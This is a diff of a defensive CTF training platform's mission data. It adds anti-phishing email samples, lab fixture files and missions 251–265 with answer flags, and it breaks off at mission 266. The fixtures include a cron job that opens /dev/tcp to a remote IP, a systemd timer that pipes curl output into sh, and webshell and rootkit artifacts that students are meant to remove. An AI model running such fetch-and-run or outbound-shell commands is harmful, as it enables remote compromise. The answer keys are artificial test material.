@@ -1,8 +1,8 @@
 /* ============================================================================
  * FuturisticSoftwares — TerminalDeck 250-Mission Hands-On CTF Arena & Virtual Lab
  * Auto-generated & mathematically verified by scripts/generate-ctf-100.mjs
- * Total: 250 Missions (Easy: 65, Normal: 75, Hard: 60, Elite: 50) | 67500 Total XP
- * Modes: 114 Direct Live-Action Operations + 136 Multi-Step Lab CTF Missions
+ * Total: 300 Missions (Easy: 75, Normal: 87, Hard: 74, Elite: 64) | 82800 Total XP
+ * Modes: 140 Direct Live-Action Operations + 160 Multi-Step Lab CTF Missions
  * Categories (9): Web | Crypto | Forensics | OSINT | Reversing | Pwn | Stego | Misc | Mobile & Hardware
  * 100% Original, Un-Googleable & Ethical Defensive Training — Zero external plagiarism, zero leaks.
  * ============================================================================ */
@@ -331,6 +331,79 @@
         "# MALICIOUS PERSISTENCE JOB DISCOVERED BY DFIR AUDIT!",
         "# Eradicate live using: rm /etc/cron.d/sys_health_sync",
         "*/5 * * * * shadow /bin/bash -c \"exec 5<>/dev/tcp/198.51.100.77/4444; echo RlN7Q1JPTl9QRVJTSVNUXzQ0NDR9 >&5\""
+      ]
+    },
+    "/var/www/html/.shell.php": {
+      "mode": "0644",
+      "owner": "www-data",
+      "lines": [
+        "<?php /* DEFACED PORTAL BACKDOOR SAMPLE (INERT TEXT ONLY) */",
+        "// Discovered during national portal integrity audit -> Eradicate live: rm /var/www/html/.shell.php",
+        "// BACKDOOR_IOC_TAG=FS{WEBSHELL_ERADICATED_261}",
+        "?>"
+      ]
+    },
+    "/etc/ld.so.preload": {
+      "mode": "0644",
+      "owner": "root",
+      "lines": [
+        "/lib/x86_64-linux-gnu/.libhide.so   # USERLAND ROOTKIT PRELOAD! Eradicate live: rm /etc/ld.so.preload",
+        "# ROOTKIT_AUDIT_TAG=FS{LD_PRELOAD_CLEAN_263}"
+      ]
+    },
+    "/etc/sudoers.d/ops": {
+      "mode": "0440",
+      "owner": "root",
+      "lines": [
+        "# CRITICAL PRIVILEGE ESCALATION RISK — www-data granted passwordless sudo!",
+        "www-data ALL=(ALL) NOPASSWD: /usr/bin/find   # Fix live: patch sudoers restrict",
+        "# AUDIT_FLAG=FS{SUDOERS_NOPASS_264}"
+      ]
+    },
+    "/var/log/nginx/ddos.log": {
+      "mode": "0644",
+      "owner": "www-data",
+      "lines": [
+        "2027-01-02T23:10:01Z [EDGE-WAF] src=198.51.100.200 reqs_per_sec=18400 uri=/login status=429 vector=L7_HTTP_FLOOD tag=FS{DDOS_L7_200}",
+        "2027-01-02T23:10:02Z [KERNEL]   tcp_syn_backlog=99% syncookies=OFF -> Enable via: patch ddos syn-cookies",
+        "2027-01-02T23:10:04Z [EDGE-WAF] Recommend: ufw deny from 198.51.100.200 && patch ddos rate-zone"
+      ]
+    },
+    "/opt/app/sbom.json": {
+      "mode": "0644",
+      "owner": "analyst",
+      "lines": [
+        "{ \"bomFormat\": \"CycloneDX\", \"specVersion\": \"1.6\",",
+        "  \"components\": [",
+        "    { \"name\": \"xml-parse-lite\", \"version\": \"1.2.0\", \"cve\": \"CVE-2026-44102\", \"cvss\": 9.1, \"fixedIn\": \"1.4.2\", \"flag\": \"FS{SBOM_CVE_44102}\" },",
+        "    { \"name\": \"safe-crypto-ed\", \"version\": \"3.1.0\", \"cve\": \"NONE\" }",
+        "  ] }"
+      ]
+    },
+    "/opt/cloud/cloudtrail.json": {
+      "mode": "0640",
+      "owner": "root",
+      "lines": [
+        "{ \"eventTime\": \"2027-01-02T22:41:09Z\", \"userIdentity\": \"dev-ci-bot\", \"sourceIPAddress\": \"203.0.113.177\",",
+        "  \"eventName\": \"iam:AttachUserPolicy\", \"policyArn\": \"arn:aws:iam::aws:policy/AdministratorAccess\",",
+        "  \"alert\": \"UNAUTHORIZED_IAM_ESCALATION\", \"auditFlag\": \"FS{CLOUDTRAIL_IAM_177}\" }"
+      ]
+    },
+    "/var/log/canary.log": {
+      "mode": "0640",
+      "owner": "root",
+      "lines": [
+        "2027-01-02T23:22:14Z [CANARY-ALERT] Decoy file \"/srv/finance/Q4_payroll_decoy.xlsx\" opened by src=10.10.25.91 user=svc_temp!",
+        "2027-01-02T23:22:15Z [CANARY-TAG]   ZERO_FALSE_POSITIVE_TRIPWIRE -> FS{CANARY_TRIPWIRE_91}"
+      ]
+    },
+    "/var/log/ransomware_edr.log": {
+      "mode": "0600",
+      "owner": "root",
+      "lines": [
+        "2027-01-02T23:30:02Z [EDR-CRITICAL] host=pos-store-01 cmd=\"lvremove -f /dev/vg0/snap_backup\" tactic=T1490(InhibitSystemRecovery)",
+        "2027-01-02T23:30:04Z [EDR-CRITICAL] Mass file rename burst: 420 files -> *.locked27 in 1.8s! Ransom_Tag=FS{RANSOM_T1490_STOP}",
+        "2027-01-02T23:30:05Z [DEFENSE-PLAYBOOK] Immediately run: isolate pos-store-01 && patch backup verify-offline"
       ]
     },
     "/etc/redis/redis.conf": {
@@ -1014,8 +1087,61 @@
     "c2-sync.fs.local": [
       "c2-sync.fs.local.          60  IN TXT   \"RlN7T1NJTlRfRE5TX1RYVF9CNjR9\"",
       "ns1.c2-sync.fs.local.      60  IN A     198.51.100.77"
+    ],
+    "gov-portal.fs.local": [
+      "gov-portal.fs.local.       300 IN A     10.10.35.60",
+      "gov-portal.fs.local.       300 IN CAA   0 issue \"letsencrypt.org\"  # Restricts rogue CA issuance! FLAG=FS{GOV_CAA_LOCK_269}",
+      "gov-portal.fs.local.       300 IN DS    44102 13 2 9F8A7B...       # DNSSEC Signed Zone! FLAG=FS{GOV_DNSSEC_44102}",
+      "gov-portal.fs.local.       300 IN TXT   \"hsts=max-age=63072000; includeSubDomains; preload\""
     ]
   },
+  "emails": {
+    "phishing_gov.eml": [
+      "=== [ANTI-PHISHING EMAIL HEADER FORENSICS :: phishing_gov.eml] ===",
+      "From: \"National Tax Refund Desk\" <alerts@tax-portal-gov.fs.local>",
+      "Return-Path: <bounce@xn--gov-portl-02a.invalid>   [CRITICAL — Punycode Homograph Lookalike Domain!]",
+      "Received: from mail.scam-relay.invalid (203.0.113.211) by mx.citizen.fs.local",
+      "Authentication-Results: spf=fail (203.0.113.211 not authorized); dkim=none; dmarc=fail action=quarantine",
+      "Phishing-URL: https://xn--gov-portl-02a.invalid/claim-refund?tok=RlN7UEhJU0hfUFVOWUNPREVfMjUxfQ==",
+      "DEFENSE: Report originating IP 203.0.113.211 + Punycode domain to CERT & run \"ufw deny from 203.0.113.211\"!"
+    ],
+    "scam_bank.eml": [
+      "=== [ANTI-SCAM BANKING FRAUD HEADER FORENSICS :: scam_bank.eml] ===",
+      "From: \"Urgent Account Suspension\" <security@my-bank-alert.invalid>",
+      "Reply-To: fraud-collector@proton-drop.invalid   [CRITICAL — Reply-To Hijack Mismatch!]",
+      "X-Originating-IP: [198.51.100.144]",
+      "Body-Excerpt: \"Click within 10 minutes and enter your 6-digit SMS OTP or lose access!\"",
+      "Embedded-Tracker-Hex: 46537b5343414d5f4f54505f50484953485f3235327d",
+      "DEFENSE: Never enter OTPs on emailed links — enable FIDO2 passkeys & sinkhole scam domain via \"patch dns sinkhole\"!"
+    ],
+    "bec_wire.eml": [
+      "=== [BUSINESS EMAIL COMPROMISE (BEC) AUDIT :: bec_wire.eml] ===",
+      "From: \"Chief Executive Officer\" <ceo@company-payro11.invalid>   [CRITICAL — Typosquatted \"11\" for \"ll\"!]",
+      "Subject: URGENT CONFIDENTIAL WIRE TRANSFER — DO NOT CALL",
+      "Authentication-Results: spf=softfail; dkim=fail; dmarc=fail",
+      "Audit-IOC: FS{BEC_TYPOSQUAT_253} | Defense: Out-of-band phone callback + \"patch mail block-lookalike\""
+    ]
+  },
+  "systemdTimers": [
+    {
+      "unit": "apt-daily.timer",
+      "state": "active",
+      "desc": "Daily Debian security updates",
+      "rogue": false
+    },
+    {
+      "unit": "fstrim.timer",
+      "state": "active",
+      "desc": "Weekly SSD discard maintenance",
+      "rogue": false
+    },
+    {
+      "unit": "rogue-sync.timer",
+      "state": "active",
+      "desc": "ExecStart=/bin/sh -c \"curl -s http://198.51.100.77/replant | sh\" # FS{SYSTEMD_PERSIST_262}",
+      "rogue": true
+    }
+  ],
   "tlsCerts": {
     "lab-vault-01.fs.local": [
       "Subject : CN=lab-vault-01.fs.local, O=FuturisticSoftwares Cyber-Range",
@@ -1275,21 +1401,21 @@
 };
   global.FS_CTF_CURRICULUM_100 = {
   "version": "6.0.0",
-  "totalQuests": 250,
-  "totalXp": 67500,
-  "liveActionCount": 114,
+  "totalQuests": 300,
+  "totalXp": 82800,
+  "liveActionCount": 140,
   "tierCounts": {
-    "easy": 65,
-    "normal": 75,
-    "hard": 60,
-    "elite": 50
+    "easy": 75,
+    "normal": 87,
+    "hard": 74,
+    "elite": 64
   },
   "categoryCounts": {
-    "Crypto": 50,
-    "Web": 73,
-    "Forensics": 34,
-    "Misc": 52,
-    "OSINT": 12,
+    "Crypto": 57,
+    "Web": 79,
+    "Forensics": 51,
+    "Misc": 67,
+    "OSINT": 17,
     "Mobile & Hardware": 9,
     "Stego": 8,
     "Reversing": 5,
@@ -1357,25 +1483,25 @@
       "label": "EASY",
       "xp": 100,
       "reqRank": 0,
-      "range": "65 Tasks"
+      "range": "75 Tasks"
     },
     "normal": {
       "label": "NORMAL",
       "xp": 200,
       "reqRank": 2,
-      "range": "75 Tasks"
+      "range": "87 Tasks"
     },
     "hard": {
       "label": "HARD",
       "xp": 350,
       "reqRank": 4,
-      "range": "60 Tasks"
+      "range": "74 Tasks"
     },
     "elite": {
       "label": "ELITE",
       "xp": 500,
       "reqRank": 6,
-      "range": "50 Tasks"
+      "range": "64 Tasks"
     }
   },
   "ranks": [
@@ -1388,14 +1514,14 @@
       "reqNormal": 0,
       "reqHard": 0,
       "reqElite": 0,
-      "unlock": "PHASE 1: EASY Tier (65 hands-on tasks + Beginner Path) + 67 Crypto/Codec Tools + Virtual Linux Lab"
+      "unlock": "PHASE 1: EASY Tier (75 hands-on tasks incl. Anti-Scam & Beginner Path) + 67 Crypto/Codec Tools + Virtual Linux Lab"
     },
     {
       "rank": 1,
       "title": "RANK 1 // TIER-1 SOC ANALYST",
-      "minSolved": 25,
-      "minXp": 2500,
-      "reqEasy": 25,
+      "minSolved": 30,
+      "minXp": 3000,
+      "reqEasy": 30,
       "reqNormal": 0,
       "reqHard": 0,
       "reqElite": 0,
@@ -1404,21 +1530,21 @@
     {
       "rank": 2,
       "title": "RANK 2 // CYBER FOUNDATIONS SPECIALIST",
-      "minSolved": 65,
-      "minXp": 6500,
-      "reqEasy": 65,
+      "minSolved": 75,
+      "minXp": 7500,
+      "reqEasy": 75,
       "reqNormal": 0,
       "reqHard": 0,
       "reqElite": 0,
-      "unlock": "PHASE 2 UNLOCKED: NORMAL/MEDIUM Tier (75 tasks) + 12 VPN Cyber-Range VMs + 50 Bug Bounty Cases"
+      "unlock": "PHASE 2 UNLOCKED: NORMAL/MEDIUM Tier (87 tasks) + 12 VPN Cyber-Range VMs + National Portal Defense"
     },
     {
       "rank": 3,
       "title": "RANK 3 // NETWORK & WEB DEFENDER (MIRAGE)",
-      "minSolved": 100,
-      "minXp": 13500,
-      "reqEasy": 65,
-      "reqNormal": 35,
+      "minSolved": 118,
+      "minXp": 16100,
+      "reqEasy": 75,
+      "reqNormal": 43,
       "reqHard": 0,
       "reqElite": 0,
       "unlock": "SECTOR MIRAGE (V-Display, VPN/WG Lab Hub, CyberRange Lab v1.0, CyberBrowser v4.0, World Preview)"
@@ -1426,68 +1552,68 @@
     {
       "rank": 4,
       "title": "RANK 4 // BLUE-TEAM SECURITY ENGINEER",
-      "minSolved": 140,
-      "minXp": 21500,
-      "reqEasy": 65,
-      "reqNormal": 75,
+      "minSolved": 162,
+      "minXp": 24900,
+      "reqEasy": 75,
+      "reqNormal": 87,
       "reqHard": 0,
       "reqElite": 0,
-      "unlock": "PHASE 3 UNLOCKED: HARD Tier (60 tasks) + Reversing, Binary Defense, Cloud/K8s & Mobile/HW Labs"
+      "unlock": "PHASE 3 UNLOCKED: HARD Tier (74 tasks) + Ransomware Defense, CloudTrail, Reversing, Binary Defense & Mobile/HW"
     },
     {
       "rank": 5,
       "title": "RANK 5 // DFIR INCIDENT RESPONDER",
-      "minSolved": 170,
-      "minXp": 32000,
-      "reqEasy": 65,
-      "reqNormal": 75,
-      "reqHard": 30,
+      "minSolved": 199,
+      "minXp": 37850,
+      "reqEasy": 75,
+      "reqNormal": 87,
+      "reqHard": 37,
       "reqElite": 0,
-      "unlock": "DFIR Forensics, Stego & Cloud Hardening Seal"
+      "unlock": "DFIR Forensics, Ransomware Containment & Cloud Hardening Seal"
     },
     {
       "rank": 6,
       "title": "RANK 6 // SENIOR THREAT HUNTER",
-      "minSolved": 200,
-      "minXp": 42500,
-      "reqEasy": 65,
-      "reqNormal": 75,
-      "reqHard": 60,
+      "minSolved": 236,
+      "minXp": 50800,
+      "reqEasy": 75,
+      "reqNormal": 87,
+      "reqHard": 74,
       "reqElite": 0,
-      "unlock": "PHASE 4 UNLOCKED: ELITE Tier (50 Apex Boss tasks across all 9 CTF Categories)"
+      "unlock": "PHASE 4 UNLOCKED: ELITE Tier (64 Sovereign Defense & Apex Boss tasks across all 9 Categories)"
     },
     {
       "rank": 7,
       "title": "RANK 7 // ADVERSARY DEFENSE SPECIALIST",
-      "minSolved": 216,
-      "minXp": 50500,
-      "reqEasy": 65,
-      "reqNormal": 75,
-      "reqHard": 60,
-      "reqElite": 16,
-      "unlock": "Red/Blue Adversary Defense Seal"
+      "minSolved": 257,
+      "minXp": 61300,
+      "reqEasy": 75,
+      "reqNormal": 87,
+      "reqHard": 74,
+      "reqElite": 21,
+      "unlock": "National Cyber-Defense & Adversary Containment Seal"
     },
     {
       "rank": 8,
       "title": "RANK 8 // PRINCIPAL SECURITY ARCHITECT",
-      "minSolved": 233,
-      "minXp": 59000,
-      "reqEasy": 65,
-      "reqNormal": 75,
-      "reqHard": 60,
-      "reqElite": 33,
-      "unlock": "Zero-Trust Enterprise Architect Seal"
+      "minSolved": 279,
+      "minXp": 72300,
+      "reqEasy": 75,
+      "reqNormal": 87,
+      "reqHard": 74,
+      "reqElite": 43,
+      "unlock": "Zero-Trust Sovereign Infrastructure Architect Seal"
     },
     {
       "rank": 9,
       "title": "RANK 9 // CISO GRANDMASTER WHITE-HAT",
-      "minSolved": 250,
-      "minXp": 67500,
-      "reqEasy": 65,
-      "reqNormal": 75,
-      "reqHard": 60,
-      "reqElite": 50,
-      "unlock": "ALL 250/250 CONQUERED — FULL UNRESTRICTED WORLD CYBER-INTEL UNLOCKED!"
+      "minSolved": 300,
+      "minXp": 82800,
+      "reqEasy": 75,
+      "reqNormal": 87,
+      "reqHard": 74,
+      "reqElite": 64,
+      "unlock": "ALL 300/300 CONQUERED — FULL UNRESTRICTED WORLD CYBER-INTEL UNLOCKED!"
     }
   ],
   "quests": [
@@ -7313,7 +7439,1171 @@
       "actionExample": "",
       "hint": "Chain: b64dec <seal> -> xor APEX <out> -> rev <out> -> atbash <out> -> flag FS{CISO_GRANDMASTER_250}",
       "toolHint": "b64dec",
-      "lesson": "CONGRATULATIONS, CISO GRANDMASTER WHITE-HAT! You conquered ALL 250/250 Un-Googleable Hands-On CTF Missions across all 9 cybersecurity disciplines (67,500 XP) — FULL UNRESTRICTED WORLD ACCESS & OFFICIAL WALL OF FAME ARE UNLOCKED!"
+      "lesson": "CONGRATULATIONS! You mastered all 250 core missions — now advance into Missions 251–300 (Citizen Anti-Scam, National Infrastructure & Sovereign Cyber Defense)!"
+    },
+    {
+      "num": 251,
+      "id": "CTF-251",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Forensics",
+      "domain": "Anti-Scam & Email DFIR",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "Citizen Shield #01: Spoofed Gov Tax Phishing Punycode Audit",
+      "prompt": "[ANTI-SCAM LAB] A scam ring emailed citizens claiming a fake tax refund! Run \"mail-inspect phishing_gov.eml\", spot the Punycode lookalike Return-Path (xn--...), and Base64-decode the ?tok= payload via \"b64dec\"!",
+      "answers": [
+        "fs{phish_punycode_251}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: mail-inspect phishing_gov.eml -> b64dec <tok_value>",
+      "toolHint": "mail-inspect",
+      "lesson": "Inspecting Return-Path, Authentication-Results (SPF/DKIM/DMARC), and xn-- Punycode domains protects citizens from fake government portals."
+    },
+    {
+      "num": 252,
+      "id": "CTF-252",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Forensics",
+      "domain": "Anti-Scam & Email DFIR",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
+      "title": "Citizen Shield #02: Fake Bank OTP Scam Tracker Extraction",
+      "prompt": "[ANTI-SCAM LAB] Run \"mail-inspect scam_bank.eml\" to expose a Reply-To hijack attempting to steal citizens' 6-digit SMS OTPs — decode Embedded-Tracker-Hex via \"hex2txt\"!",
+      "answers": [
+        "fs{scam_otp_phish_252}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Chain: mail-inspect scam_bank.eml -> hex2txt <hex>",
+      "toolHint": "mail-inspect",
+      "lesson": "Real banks never demand 6-digit OTP codes via urgent email links; stripping tracker IOCs helps CERT shut down scam relays fast."
+    },
+    {
+      "num": 253,
+      "id": "CTF-253",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Forensics",
+      "domain": "Anti-Scam & Email DFIR",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "Citizen Shield #03: CEO Typosquatting BEC Header Hunt",
+      "prompt": "[ANTI-SCAM LAB] Inspect \"mail-inspect bec_wire.eml\" — scammers swapped \"ll\" for \"11\" in the sender domain to trick finance staff! Extract the Audit-IOC FS{...} flag!",
+      "answers": [
+        "fs{bec_typosquat_253}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: mail-inspect bec_wire.eml and read the Audit-IOC line.",
+      "toolHint": "mail-inspect",
+      "lesson": "Typosquatted domains (\"payro11\") plus urgency pressure (\"DO NOT CALL\") are textbook Business Email Compromise indicators."
+    },
+    {
+      "num": 254,
+      "id": "CTF-254",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Misc",
+      "domain": "Anti-Scam Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Citizen Shield #04: Live Phishing Relay IP Firewall Block",
+      "prompt": "[⚡ LIVE ACTION] From \"mail-inspect phishing_gov.eml\", identify the scam relay IP (203.0.113.211) that failed SPF and BLOCK it LIVE on the perimeter gateway via \"ufw deny from 203.0.113.211\"!",
+      "answers": [
+        "fs{blocked_phish_211}"
+      ],
+      "actionPatterns": [
+        "^(ufw\\s+deny\\s+(from\\s+)?|nft\\s+drop\\s+|block-ip\\s+)203\\.0\\.113\\.211\\b"
+      ],
+      "actionExample": "ufw deny from 203.0.113.211",
+      "hint": "Step 1: mail-inspect phishing_gov.eml  |  Step 2: ufw deny from 203.0.113.211",
+      "toolHint": "ufw",
+      "lesson": "Blocking verified phishing relay IPs immediately halts bulk scam waves targeting employees and citizens."
+    },
+    {
+      "num": 255,
+      "id": "CTF-255",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Misc",
+      "domain": "Anti-Scam Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Field Ready",
+      "title": "Citizen Shield #05: Live Scam Domain DNS Sinkhole",
+      "prompt": "[⚡ LIVE ACTION] Protect every workstation on the local network from accidentally visiting fake banking/gov scam domains by enabling protective DNS sinkholing LIVE via \"patch dns sinkhole\"!",
+      "answers": [
+        "fs{patch_dns_sinkhole}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+dns\\s+sinkhole$"
+      ],
+      "actionExample": "patch dns sinkhole",
+      "hint": "Execute live command: patch dns sinkhole",
+      "toolHint": "patch",
+      "lesson": "Protective DNS sinkholes redirect known scam and malware domains to a safe warning page before any credential is entered."
+    },
+    {
+      "num": 256,
+      "id": "CTF-256",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Misc",
+      "domain": "Anti-Scam Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Citizen Shield #06: Live Lookalike & Punycode Mail Filter",
+      "prompt": "[⚡ LIVE ACTION] Block incoming typosquatted and xn-- Punycode homograph domains at the mail gateway LIVE via \"patch mail block-lookalike\"!",
+      "answers": [
+        "fs{patch_mail_lookalike}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+mail\\s+block-lookalike$"
+      ],
+      "actionExample": "patch mail block-lookalike",
+      "hint": "Execute live command: patch mail block-lookalike",
+      "toolHint": "patch",
+      "lesson": "Quarantining newly registered lookalike and Punycode lookalike domains neutralizes impersonation scams before they reach inboxes."
+    },
+    {
+      "num": 257,
+      "id": "CTF-257",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "OSINT",
+      "domain": "Anti-Scam & OSINT",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "Citizen Shield #07: Scam Infrastructure IOC Extraction",
+      "prompt": "[OSINT/DFIR LAB] Run built-in \"iocs Scam alert from 198.51.100.144 via https://fake-aid.invalid contact fraud@scam.invalid CVE-2026-9901\" to test offline IOC extraction — submit the extracted IPv4!",
+      "answers": [
+        "198.51.100.144"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: iocs Scam alert from 198.51.100.144 ... and read IPv4.",
+      "toolHint": "iocs",
+      "lesson": "Extracting structured IOCs (IPs, URLs, emails, hashes) lets defenders file clean takedown tickets with registrars and CERTs."
+    },
+    {
+      "num": 258,
+      "id": "CTF-258",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Crypto",
+      "domain": "Anti-Scam & Crypto",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Warmup",
+      "title": "Citizen Shield #08: Fake Support Wallet Seed Audit Education",
+      "prompt": "[CRYPTO LAB] Scammers lure victims into pasting 12-word recovery phrases on phishing sites! Decode this offline citizen-safety warning (Base64): \"RlN7TkVWRVJfU0hBUkVfU0VFRF8yNTh9\" via \"b64dec\"!",
+      "answers": [
+        "fs{never_share_seed_258}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: b64dec <string>",
+      "toolHint": "b64dec",
+      "lesson": "No legitimate developer, bank, or government agency will EVER ask for your 12/24-word seed phrase or OTP code."
+    },
+    {
+      "num": 259,
+      "id": "CTF-259",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Forensics",
+      "domain": "Anti-Scam Defense",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Field Ready",
+      "title": "Citizen Shield #09: Lawful CERT Scam Report Hash Seal",
+      "prompt": "[DFIR LAB] Prepare tamper-proof evidence for police/CERT takedown: hash the evidence string \"cert-phish-203.0.113.211\" with \"hash cert-phish-203.0.113.211\" and submit the first 10 hex chars!",
+      "answers": [
+        "efcf2b174e",
+        "efcf2b174ed739a0f583e77217a8ec9e8c1641fda9cfb5fc30ca6b5a421e0431"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: hash cert-phish-203.0.113.211 -> first 10 hex chars of SHA-256.",
+      "toolHint": "hash",
+      "lesson": "Attaching SHA-256 digests and UTC timestamps preserves legal chain-of-custody when reporting cybercrime to authorities."
+    },
+    {
+      "num": 260,
+      "id": "CTF-260",
+      "tier": "easy",
+      "tierLabel": "EASY",
+      "xp": 100,
+      "reqRank": 0,
+      "category": "Web",
+      "domain": "Anti-Scam Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Warmup",
+      "title": "Citizen Shield #10: Live Citizen Browser Phishing Guard",
+      "prompt": "[⚡ LIVE ACTION] Enforce strict browser Safe-Browsing & DNS-over-HTTPS anti-scam filtering across managed endpoints LIVE via \"patch browser safe-guard\"!",
+      "answers": [
+        "fs{patch_browser_guard}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+browser\\s+safe-guard$"
+      ],
+      "actionExample": "patch browser safe-guard",
+      "hint": "Execute live command: patch browser safe-guard",
+      "toolHint": "patch",
+      "lesson": "Hardened browser policies block malicious redirects, drive-by downloads, and fake login popups for everyday users."
+    },
+    {
+      "num": 261,
+      "id": "CTF-261",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Forensics",
+      "domain": "Portal Defacement DFIR",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Infra Shield #01: Live Webshell Backdoor Eradication",
+      "prompt": "[⚡ LIVE ACTION] A defacement actor planted a hidden webshell at \"/var/www/html/.shell.php\"! Inspect it via \"cat /var/www/html/.shell.php\" then eradicate it LIVE using \"rm /var/www/html/.shell.php\"!",
+      "answers": [
+        "fs{webshell_eradicated_261}"
+      ],
+      "actionPatterns": [
+        "^rm\\s+(-[rf]+\\s+)?/var/www/html/\\.shell\\.php$"
+      ],
+      "actionExample": "rm /var/www/html/.shell.php",
+      "hint": "Step 1: cat /var/www/html/.shell.php  |  Step 2: rm /var/www/html/.shell.php",
+      "toolHint": "rm",
+      "lesson": "Finding hidden dotfile webshells (.shell.php) and closing the upload flaw stops repeated public portal defacements."
+    },
+    {
+      "num": 262,
+      "id": "CTF-262",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Forensics",
+      "domain": "Linux Persistence DFIR",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Infra Shield #02: Live Rogue Systemd Timer Eradication",
+      "prompt": "[⚡ LIVE ACTION] Run \"systemctl list-timers\" to spot a rogue persistence timer (\"rogue-sync.timer\") silently replanting malware! Disable it LIVE via \"systemctl disable rogue-sync.timer\"!",
+      "answers": [
+        "fs{systemd_persist_262}"
+      ],
+      "actionPatterns": [
+        "^systemctl\\s+(disable|stop|mask)(\\s+--now)?\\s+rogue-sync\\.timer$"
+      ],
+      "actionExample": "systemctl disable rogue-sync.timer",
+      "hint": "Step 1: systemctl list-timers  |  Step 2: systemctl disable rogue-sync.timer",
+      "toolHint": "systemctl",
+      "lesson": "Auditing systemd timers alongside cron jobs is essential on modern Linux servers because attackers hide persistence in /etc/systemd/system."
+    },
+    {
+      "num": 263,
+      "id": "CTF-263",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Forensics",
+      "domain": "Linux Rootkit Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Solid Logic",
+      "title": "Infra Shield #03: Live LD_PRELOAD Userland Rootkit Removal",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/etc/ld.so.preload\" via \"cat /etc/ld.so.preload\" — a stealth userland rootkit (.libhide.so) hooks every process! Eradicate it LIVE via \"rm /etc/ld.so.preload\"!",
+      "answers": [
+        "fs{ld_preload_clean_263}"
+      ],
+      "actionPatterns": [
+        "^rm\\s+(-[rf]+\\s+)?/etc/ld\\.so\\.preload$"
+      ],
+      "actionExample": "rm /etc/ld.so.preload",
+      "hint": "Step 1: cat /etc/ld.so.preload  |  Step 2: rm /etc/ld.so.preload",
+      "toolHint": "rm",
+      "lesson": "Inspecting /etc/ld.so.preload catches userland rootkits that hide rogue processes and files from standard tools."
+    },
+    {
+      "num": 264,
+      "id": "CTF-264",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Misc",
+      "domain": "Linux Privilege Defense",
+      "missionType": "live-action",
+      "difficultyFeel": "Tactical",
+      "title": "Infra Shield #04: Live Sudoers NOPASSWD Escalation Lock",
+      "prompt": "[⚡ LIVE ACTION] Inspect \"/etc/sudoers.d/ops\" via \"cat /etc/sudoers.d/ops\" — www-data has passwordless sudo on /usr/bin/find (instant root escalation)! Seal sudoers LIVE via \"patch sudoers restrict\"!",
+      "answers": [
+        "fs{sudoers_nopass_264}",
+        "fs{patch_sudoers}"
+      ],
+      "actionPatterns": [
+        "^patch\\s+sudoers\\s+restrict$"
+      ],
+      "actionExample": "patch sudoers restrict",
+      "hint": "Step 1: cat /etc/sudoers.d/ops  |  Step 2: patch sudoers restrict",
+      "toolHint": "patch",
+      "lesson": "Never grant web service accounts (www-data) NOPASSWD sudo rights on binaries like find, vim, python, or tar."
+    },
+    {
+      "num": 265,
+      "id": "CTF-265",
+      "tier": "normal",
+      "tierLabel": "NORMAL",
+      "xp": 200,
+      "reqRank": 2,
+      "category": "Forensics",
+      "domain": "DDoS & Availability Defense",
+      "missionType": "lab-ctf",
+      "difficultyFeel": "Solid Logic",
+      "title": "Infra Shield #05: Layer-7 HTTP Flood Log Triage",
+      "prompt": "[FORENSICS LAB] Inspect \"/var/log/nginx/ddos.log\" via \"cat /var/log/nginx/ddos.log\" — spot the 18,400 req/s flood hitting /login and capture its FS{...} tag!",
+      "answers": [
+        "fs{ddos_l7_200}"
+      ],
+      "actionPatterns": [],
+      "actionExample": "",
+      "hint": "Run: cat /var/log/nginx/ddos.log",
+      "toolHint": "cat",
+      "lesson": "Correlating HTTP 429 spikes and source subnets rapidly separates real Layer-7 DDoS floods from normal traffic surges."
+    },
+    {
+      "num": 266,
+      "id": "CTF-266",
+      "tier": "normal",
